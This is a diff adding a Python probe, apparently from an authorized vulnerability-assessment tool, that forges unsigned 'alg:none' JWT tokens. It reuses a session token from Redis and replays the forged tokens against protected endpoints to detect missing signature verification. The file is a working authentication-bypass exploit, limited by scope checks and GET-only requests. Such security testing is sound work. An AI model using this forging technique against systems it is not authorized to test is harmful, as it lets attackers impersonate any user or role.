@@ -1,0 +1,161 @@
+#!/usr/bin/env python3
+"""JWT signature-bypass probe (alg:none / unsigned-token forgery).
+
+A server that does not verify the JWT signature accepts a token whose header
+says `{"alg":"none"}` with an empty signature — an attacker can then mint a
+token with any claims (admin role, another user's id). This probe:
+
+  1. Loads a VALID bearer token for the run from Redis (vapt:webcookie:<run>:*).
+  2. Finds an oracle endpoint among --urls that is genuinely protected: it
+     returns 2xx with the valid token but 401/403 both unauthenticated AND with
+     a tampered-signature token (so a pass is really signature-dependent).
+  3. Forges an `alg:none` token with the SAME payload and an empty signature and
+     replays it. If the protected endpoint now returns 2xx, the signature is not
+     verified — critical authentication bypass (forge any identity).
+
+Confirmation is differential (valid 2xx, anon/garbage 401, forged 2xx), so a
+public or always-200 endpoint can never produce a finding. Read-only (GET only),
+bounded, in-scope only, never raises.
+"""
+from __future__ import annotations
+
+import argparse
+import base64
+import json
+import os
+import sys
+import time
+from urllib.parse import urlparse
+
+try:
+    import requests
+except Exception as e:  # pragma: no cover
+    print(json.dumps({"error": f"requests not available: {e}", "findings": []}))
+    sys.exit(0)
+
+_UA = "vapt-jwt-forge-probe/1.0 (authorized assessment)"
+_TIMEOUT = 10
+_DENY = {401, 403}
+
+
+def _b64u(raw: bytes) -> str:
+    return base64.urlsafe_b64encode(raw).rstrip(b"=").decode()
+
+
+def _b64u_dec(s: str) -> bytes:
+    return base64.urlsafe_b64decode(s + "=" * (-len(s) % 4))
+
+
+def _bearer_from_redis(run_id: str) -> str:
+    if not run_id:
+        return ""
+    try:
+        import redis
+        r = redis.Redis.from_url(
+            os.environ.get("VAPT_REDIS_URL", "redis://localhost:6379/0"), socket_timeout=3)
+        for slot in ("A", "B", "C"):
+            v = r.get(f"vapt:webcookie:{run_id}:{slot}")
+            if not v:
+                continue
+            c = v.decode() if isinstance(v, bytes) else str(v)
+            if c.startswith("Authorization=Bearer "):
+                return c.split("=", 1)[1].split(" ", 1)[1]
+            # a raw jwt stored directly?
+            if c.count(".") == 2 and c.startswith("eyJ"):
+                return c
+    except Exception:
+        pass
+    return ""
+
+
+def _get(url, headers, budget):
+    if budget[0] <= 0:
+        return None
+    budget[0] -= 1
+    for _ in range(3):
+        try:
+            r = requests.get(url, headers=headers, timeout=_TIMEOUT,
+                             allow_redirects=False, verify=False)
+            time.sleep(0.1)
+            return r
+        except Exception:
+            time.sleep(0.4)
+    return None
+
+
+def main() -> int:
+    ap = argparse.ArgumentParser()
+    ap.add_argument("--target", required=True)
+    ap.add_argument("--urls", default="")
+    ap.add_argument("--insecure", action="store_true")
+    args = ap.parse_args()
+    try:
+        requests.packages.urllib3.disable_warnings()
+    except Exception:
+        pass
+
+    host = urlparse(args.target if "://" in args.target else "//" + args.target).hostname or args.target
+    findings: list[dict] = []
+    trace: list[dict] = []
+
+    token = _bearer_from_redis(os.environ.get("VAPT_RUN_ID", "").strip())
+    if not token or token.count(".") != 2:
+        print(json.dumps({"findings": [], "trace": [{"note": "no valid JWT in session; skipped"}]}))
+        return 0
+
+    h_b64, p_b64, _sig = token.split(".")
+    try:
+        payload = json.loads(_b64u_dec(p_b64))
+    except Exception:
+        print(json.dumps({"findings": [], "trace": [{"note": "token payload not decodable"}]}))
+        return 0
+
+    # Forge an alg:none token with the same payload and empty signature.
+    forged_none = (_b64u(json.dumps({"alg": "none", "typ": "JWT"}).encode())
+                   + "." + _b64u(json.dumps(payload).encode()) + ".")
+    garbage = f"{h_b64}.{p_b64}.AAAAAAAA"   # valid structure, invalid signature
+
+    urls = []
+    for u in (args.urls or "").split(","):
+        u = u.strip().split("#")[0].split("?")[0]
+        if u.lower().startswith(("http://", "https://")) and (urlparse(u).hostname or "").lower() == host.lower():
+            if u not in urls:
+                urls.append(u)
+
+    budget = [40]
+    confirmed = False
+    for u in urls[:20]:
+        if confirmed or budget[0] <= 0:
+            break
+        valid = _get(u, {"User-Agent": _UA, "Authorization": "Bearer " + token}, budget)
+        if valid is None or not (200 <= valid.status_code < 300):
+            continue
+        anon = _get(u, {"User-Agent": _UA}, budget)
+        garb = _get(u, {"User-Agent": _UA, "Authorization": "Bearer " + garbage}, budget)
+        # Oracle must be signature-dependent: denied anon AND with a bad sig.
+        if not (anon is not None and anon.status_code in _DENY
+                and garb is not None and garb.status_code in _DENY):
+            continue
+        forged = _get(u, {"User-Agent": _UA, "Authorization": "Bearer " + forged_none}, budget)
+        trace.append({"oracle": u, "valid": valid.status_code,
+                      "anon": anon.status_code, "garbage_sig": garb.status_code,
+                      "alg_none": (forged.status_code if forged else None)})
+        if forged is not None and 200 <= forged.status_code < 300:
+            confirmed = True
+            findings.append({
+                "type": "jwt_signature_not_verified", "severity": "critical",
+                "url": u, "param": "Authorization", "confirmed": True,
+                "evidence": (f"Forged alg:none JWT (empty signature) accepted on a "
+                             f"signature-protected endpoint: valid={valid.status_code}, "
+                             f"anon={anon.status_code}, tampered-sig={garb.status_code}, "
+                             f"alg:none={forged.status_code}. An attacker can mint a "
+                             f"token with any identity/role (full authentication bypass)."),
+            })
+
+    print(json.dumps({"findings": findings, "trace": trace[:20],
+                      "budget_used": 40 - budget[0]}))
+    return 0
+
+
+if __name__ == "__main__":
+    sys.exit(main())
